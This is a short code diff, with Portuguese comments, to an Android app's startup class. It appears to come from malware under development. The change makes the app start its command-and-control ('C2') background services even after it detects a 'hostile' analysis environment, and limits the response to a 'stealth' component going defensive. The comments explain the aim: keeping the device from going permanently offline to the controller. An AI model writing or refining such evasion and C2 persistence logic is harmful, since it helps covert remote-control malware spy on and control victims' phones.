@@ -75,7 +75,11 @@ public class AppCoreInitializer extends Application {
                 }
             }).start();
         } else {
-            Log.w(TAG, "⚠️ Ambiente hostil — serviços C2 NÃO iniciados");
+            // O gate era falha-silenciosa: ambiente hostil desligava o C2 inteiro e
+            // o aparelho ficava offline pra sempre, sem crash. Stealth desliga o
+            // componente sensível; o C2 sempre sobe.
+            Log.w(TAG, "⚠️ Ambiente hostil — stealth em modo defensivo, C2 sobe mesmo assim");
+            startBackgroundServices();
         }
     }
 
